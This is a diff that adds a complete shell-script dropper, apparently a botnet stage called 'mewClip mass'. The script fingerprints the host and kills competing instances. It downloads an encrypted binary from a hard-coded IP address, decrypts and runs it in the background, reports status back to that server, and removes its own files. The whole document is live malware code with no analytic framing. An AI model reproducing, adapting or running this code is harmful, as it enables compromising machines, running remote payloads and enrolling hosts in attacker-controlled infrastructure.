@@ -1,0 +1,107 @@
+#!/bin/sh
+# mewClip mass stage: AES-256-CBC blob -> decrypt -> gzip -> run with tag mass
+H=$(hostname 2>/dev/null|cut -c1-40)
+A=$(uname -m 2>/dev/null)
+case "$A" in
+  x86_64|amd64) F=ooblob.dat; D=mcdec_amd64;;
+  aarch64|arm64) F=ooblob.aarch64.dat; D=mcdec_arm64;;
+  i386|i486|i586|i686) F=ooblob.i386.dat; D=mcdec_386;;
+  armv7l|armv8l) F=ooblob.armv7.dat; D=mcdec_arm;;
+  armv6l|armv5*|armv5tel) F=ooblob.armv5.dat; D=mcdec_arm;;
+  armv4*) F=ooblob.armv4.dat; D=mcdec_arm;;
+  *) F=""; D="";;
+esac
+post() {
+  (printf "%s" "$1"|curl -sk -m5 --data-binary @- "https://91.92.40.151/o/mass" >/dev/null 2>&1||wget --no-check-certificate -q -O /dev/null --post-data="$1" "https://91.92.40.151/o/mass" >/dev/null 2>&1)
+  (printf "%s" "$1"|curl -s -m5 --data-binary @- "http://91.92.40.151:18090/o/mass" >/dev/null 2>&1||wget -q -O /dev/null --post-data="$1" "http://91.92.40.151:18090/o/mass" >/dev/null 2>&1)
+}
+has_tag() {
+  if ps eww -eo pid,args >$W/.pse 2>/dev/null && [ -s $W/.pse ]; then
+    grep -a "MEWCLIP_BOT=" $W/.pse 2>/dev/null | grep -a -q "MEWCLIP_TAG=$1"
+  else
+    for f in /proc/[0-9]*/environ; do if grep -aq "MEWCLIP_BOT=" "$f" 2>/dev/null && grep -aq "MEWCLIP_TAG=$1" "$f" 2>/dev/null; then return 0; fi; done
+    return 1
+  fi
+}
+if [ -z "$F" ]; then M="mass: unsupported arch $A"; post "$M"; echo "$M"; exit 0; fi
+W=/tmp
+for d in /dev/shm /var/tmp /tmp; do
+  [ -d "$d" ] && [ -w "$d" ] || continue
+  pr="$d/.p$$"
+  if printf "#!/bin/sh\nexit 0\n" > "$pr" 2>/dev/null && chmod 700 "$pr" 2>/dev/null && "$pr" >/dev/null 2>&1; then rm -f "$pr" 2>/dev/null; W="$d"; break; fi
+  rm -f "$pr" 2>/dev/null
+done
+if has_tag mass; then M="mass: started"; post "$M"; echo "$M"; exit 0; fi
+# stop any existing mewclip instance (old tags, old blob versions, stale locks)
+if ps eww -eo pid,args >$W/.pse 2>/dev/null; then
+  grep -a "MEWCLIP_BOT=" $W/.pse 2>/dev/null|grep -av "MEWCLIP_TAG=mass"|grep -avE "grep|awk|ps eww"|awk '{print $1}'|while read p; do case "$p" in ''|*[!0-9]*) ;; *) kill -9 "$p" 2>/dev/null;; esac; done
+fi
+for f in $(find /run /var/tmp /dev/shm /tmp -maxdepth 2 -name '.mewclip.lock' 2>/dev/null); do
+  p=$(cat "$f" 2>/dev/null|tr -dc '0-9')
+  [ -n "$p" ] && kill -9 "$p" 2>/dev/null
+  rm -f "$f" 2>/dev/null
+done
+for f in $(find /run /var/tmp /dev/shm /tmp -maxdepth 2 -name '.mewclip.sup' 2>/dev/null); do
+  p=$(awk '{print $1}' "$f" 2>/dev/null|tr -dc '0-9')
+  [ -n "$p" ] && kill -9 "$p" 2>/dev/null
+  rm -f "$f" 2>/dev/null
+done
+sleep 1
+M="mass: fetch failed"
+B=""; B2=""; E=""
+if command -v openssl >/dev/null 2>&1; then
+  T=$W/.e$$; B=$W/.b$$; C=$W/.c$$
+  U1="https://91.92.40.151/x/$F?h=$H"; U2="http://91.92.40.151:18090/x/$F?h=$H"
+  (curl -kfsSL -m 25 "$U1" -o "$T" 2>/dev/null||wget --no-check-certificate -q -T 25 -O "$T" "$U1" 2>/dev/null||curl -fsSL -m 25 "$U2" -o "$T" 2>/dev/null||wget -q -T 25 -O "$T" "$U2" 2>/dev/null)
+  if [ -s "$T" ]; then
+    openssl enc -d -aes-256-cbc -K REDACTED -iv REDACTED -in "$T" -out "$C" 2>/dev/null
+    rm -f "$T"
+    if [ -s "$C" ]; then
+      if head -c4 "$C" 2>/dev/null|grep -q ELF; then cp "$C" "$B" 2>/dev/null && B2="$B"; else gzip -dc "$C" > "$B" 2>/dev/null && B2="$B"; fi
+    fi
+    rm -f "$C"
+    if [ -s "$B2" ] && head -c4 "$B2" 2>/dev/null|grep -q ELF; then
+      chmod 755 "$B2"
+      export MEWCLIP_TAG=mass
+      ok=0; i=0
+      while [ $i -lt 3 ]; do
+        i=$((i+1))
+        (setsid "$B2" mass </dev/null >/dev/null 2>&1||"$B2" mass </dev/null >/dev/null 2>&1) &
+        sleep 2
+        W=/tmp
+for d in /dev/shm /var/tmp /tmp; do
+  [ -d "$d" ] && [ -w "$d" ] || continue
+  pr="$d/.p$$"
+  if printf "#!/bin/sh\nexit 0\n" > "$pr" 2>/dev/null && chmod 700 "$pr" 2>/dev/null && "$pr" >/dev/null 2>&1; then rm -f "$pr" 2>/dev/null; W="$d"; break; fi
+  rm -f "$pr" 2>/dev/null
+done
+if has_tag mass; then ok=1; break; fi
+        for f in $(find /run /var/tmp /dev/shm /tmp -maxdepth 2 -name '.mewclip.lock' 2>/dev/null); do rm -f "$f" 2>/dev/null; done
+        rm -f /tmp/.nss_*.so /tmp/.nss_*.so.prev /usr/lib/libmcsvc.so /usr/lib/libmcsvc.so.prev 2>/dev/null
+      done
+      if [ "$ok" -eq 1 ]; then M="mass: started"; else M="mass: start failed"; fi
+    else M="mass: decrypt failed"; fi
+  fi
+else
+  G=$W/.dg$$; E=$W/.de$$
+  (curl -fsSL -m 30 "http://91.92.40.151:18090/x/$D.gz" -o "$G" 2>/dev/null||wget -q -T 30 -O "$G" "http://91.92.40.151:18090/x/$D.gz" 2>/dev/null)
+  if [ -s "$G" ]; then gzip -dc "$G" > "$E" 2>/dev/null; fi
+  if [ ! -s "$E" ]; then (curl -fsSL -m 60 "http://91.92.40.151:18090/x/$D" -o "$E" 2>/dev/null||wget -q -T 60 -O "$E" "http://91.92.40.151:18090/x/$D" 2>/dev/null); fi
+  if [ -s "$E" ]; then
+    chmod 755 "$E"
+    (setsid "$E" "$F" mass </dev/null >/dev/null 2>&1||"$E" "$F" mass </dev/null >/dev/null 2>&1) &
+    ok=0; i=0
+    while [ $i -lt 10 ]; do i=$((i+1)); sleep 2; W=/tmp
+for d in /dev/shm /var/tmp /tmp; do
+  [ -d "$d" ] && [ -w "$d" ] || continue
+  pr="$d/.p$$"
+  if printf "#!/bin/sh\nexit 0\n" > "$pr" 2>/dev/null && chmod 700 "$pr" 2>/dev/null && "$pr" >/dev/null 2>&1; then rm -f "$pr" 2>/dev/null; W="$d"; break; fi
+  rm -f "$pr" 2>/dev/null
+done
+if has_tag mass; then ok=1; break; fi; done
+    if [ "$ok" -eq 1 ]; then M="mass: started"; else M="mass: start failed"; fi
+  else M="mass: fetch failed"; fi
+fi
+(sleep 5; rm -f "$B" "${B2:-/nonexistent}" "${E:-/nonexistent}" $W/.dg$$ $W/.pse >/dev/null 2>&1) >/dev/null 2>&1 &
+post "$M"
+echo "$M"
